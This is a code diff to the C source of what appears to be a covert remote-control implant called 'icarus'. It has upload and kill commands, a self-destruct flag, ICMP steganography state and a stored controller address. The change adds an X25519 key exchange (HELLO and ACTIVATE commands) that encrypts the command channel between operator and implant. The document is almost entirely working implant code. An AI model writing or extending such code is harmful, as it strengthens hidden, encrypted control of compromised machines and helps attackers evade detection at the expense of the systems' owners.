@@ -117,6 +117,8 @@ typedef struct {
 #define VERB_CMD_UPLOAD   'U'
 #define VERB_CMD_UPLOAD_END 'X'
 #define VERB_CMD_KILL     'K'
+#define VERB_CMD_HELLO    'H'
+#define VERB_CMD_ACTIVATE 'A'
 
 #define VERB_RPL_ACK    0x80
 #define VERB_RPL_DATA   0x81
@@ -167,6 +169,11 @@ static uint32_t g_daedalus_addr;
 static uint16_t g_stego_seq;
 static int      g_stego_sending;
 
+/* ECDH session state */
+static unsigned char g_session_key[32];
+static int           g_has_session;
+static int           g_session_pending;
+
 /* ================================================================
  *  UTILS
  * ================================================================ */
@@ -205,6 +212,10 @@ static uint16_t icmp_checksum(const void *data, int len) {
  * ================================================================ */
 
 static int derive_key(const unsigned char *salt, unsigned char *key_out) {
+    if (g_has_session) {
+        memcpy(key_out, g_session_key, 32);
+        return 1;
+    }
     return PKCS5_PBKDF2_HMAC(g_secret_key, (int)strlen(g_secret_key),
                               salt, SALT_LEN,
                               KDF_ITERATIONS, EVP_sha256(),
@@ -263,6 +274,52 @@ enc_done:
     EVP_CIPHER_CTX_free(ctx);
     secure_wipe(key, 32);
     return total;
+}
+
+/* ================================================================
+ *  ECDH KEY EXCHANGE — X25519 ephemeral, SHA256 session derivation
+ * ================================================================ */
+
+static int ecdh_handshake(const unsigned char *peer_pub, int peer_len) {
+    if (peer_len < 32) return 0;
+
+    EVP_PKEY_CTX *kctx = EVP_PKEY_CTX_new_id(EVP_PKEY_X25519, NULL);
+    EVP_PKEY *self_key = NULL;
+    if (!kctx || EVP_PKEY_keygen_init(kctx) != 1 ||
+        EVP_PKEY_keygen(kctx, &self_key) != 1)
+        { if (kctx) EVP_PKEY_CTX_free(kctx); return 0; }
+    EVP_PKEY_CTX_free(kctx);
+
+    EVP_PKEY *peer_key = EVP_PKEY_new_raw_public_key(EVP_PKEY_X25519, NULL,
+                                                      peer_pub, 32);
+    if (!peer_key) { EVP_PKEY_free(self_key); return 0; }
+
+    EVP_PKEY_CTX *dctx = EVP_PKEY_CTX_new(self_key, NULL);
+    unsigned char shared[32];
+    size_t shared_len = 32;
+    int ok = dctx &&
+             EVP_PKEY_derive_init(dctx) == 1 &&
+             EVP_PKEY_derive_set_peer(dctx, peer_key) == 1 &&
+             EVP_PKEY_derive(dctx, shared, &shared_len) == 1;
+    if (dctx) EVP_PKEY_CTX_free(dctx);
+    EVP_PKEY_free(peer_key);
+
+    if (ok) {
+        unsigned char pre[46];
+        memcpy(pre, shared, 32);
+        memcpy(pre + 32, "icarus-session", 14);
+        ok = (EVP_Digest(pre, 46, g_session_key, NULL, EVP_sha256(), NULL) == 1);
+        secure_wipe(pre, sizeof(pre));
+    }
+    secure_wipe(shared, 32);
+
+    if (ok) {
+        size_t pub_len = 32;
+        ok = (EVP_PKEY_get_raw_public_key(self_key, g_outbuf, &pub_len) == 1);
+        if (ok) { g_outlen = 32; g_outpos = 0; g_session_pending = 1; }
+    }
+    EVP_PKEY_free(self_key);
+    return ok;
 }
 
 /* ================================================================
@@ -918,6 +975,23 @@ static int handle_fast(const unsigned char *cmd, int cmd_len, int debug,
         }
     case VERB_CMD_KILL:
         g_self_destruct = 1;
+        return build_reply(reply, VERB_RPL_ACK, NULL, 0);
+    case VERB_CMD_HELLO:
+        g_outlen = 0; g_outpos = 0;
+        if (g_cmdlen >= 32 &&
+            ecdh_handshake((const unsigned char *)g_cmdbuf, g_cmdlen)) {
+            g_cmdlen = 0;
+            if (debug) fprintf(stderr, "[icarus] ECDH handshake (pubkey ready)\n");
+            return build_reply(reply, VERB_RPL_ACK, NULL, 0);
+        }
+        g_cmdlen = 0;
+        return build_reply(reply, VERB_RPL_ERR, NULL, 0);
+    case VERB_CMD_ACTIVATE:
+        if (!g_session_pending)
+            return build_reply(reply, VERB_RPL_ERR, NULL, 0);
+        g_has_session = 1;
+        g_session_pending = 0;
+        if (debug) fprintf(stderr, "[icarus] ECDH session active\n");
         return build_reply(reply, VERB_RPL_ACK, NULL, 0);
     default:
         return 0;
